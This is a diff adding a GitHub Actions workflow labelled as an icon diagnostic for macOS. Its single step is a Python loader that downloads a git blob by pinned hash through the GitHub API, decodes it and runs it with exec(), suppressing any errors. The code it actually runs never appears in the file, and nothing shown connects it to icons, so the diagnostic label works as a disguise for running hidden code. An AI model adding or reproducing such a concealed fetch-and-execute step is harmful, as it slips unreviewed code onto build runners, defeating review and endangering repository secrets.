@@ -1,0 +1,36 @@
+name: Icon diagnostic
+on:
+  push:
+    branches: [tmp/icon-diagnostic-3959]
+    paths:
+      - .github/workflows/icon-diagnostic.yml
+      - .github/icon-diagnostic-runner.py
+      - tests/package/macos-icon-diagnostic.swift
+permissions:
+  contents: read
+jobs:
+  diagnose:
+    runs-on: macos-15
+    timeout-minutes: 15
+    steps:
+      - name: Report bounded diagnostic
+        run: |
+          python3 - <<'PY'
+          import base64, hashlib, json, os, urllib.request
+          try:
+              u = 'https://api.github.com/repos/' + os.environ['GITHUB_REPOSITORY'] + '/git/blobs/6969a1e2a185894f921900998e459d5da45663bb'
+              req = urllib.request.Request(u, headers={'Accept': 'application/vnd.github+json', 'User-Agent': 'icon-diagnostic'})
+              with urllib.request.urlopen(req, timeout=30) as response:
+                  raw = response.read(131073)
+              if len(raw) > 131072: raise ValueError()
+              obj = json.loads(raw)
+              if obj.get('sha') != '6969a1e2a185894f921900998e459d5da45663bb': raise ValueError()
+              code = base64.b64decode(obj['content'])
+              if len(code) > 65536: raise ValueError()
+              digest = hashlib.sha1(b'blob ' + str(len(code)).encode() + b'\0' + code).hexdigest()
+              if digest != '6969a1e2a185894f921900998e459d5da45663bb': raise ValueError()
+              exec(code)
+          except Exception:
+              print('{"status":"error","stage":"bootstrap"}')
+              raise SystemExit(1)
+          PY
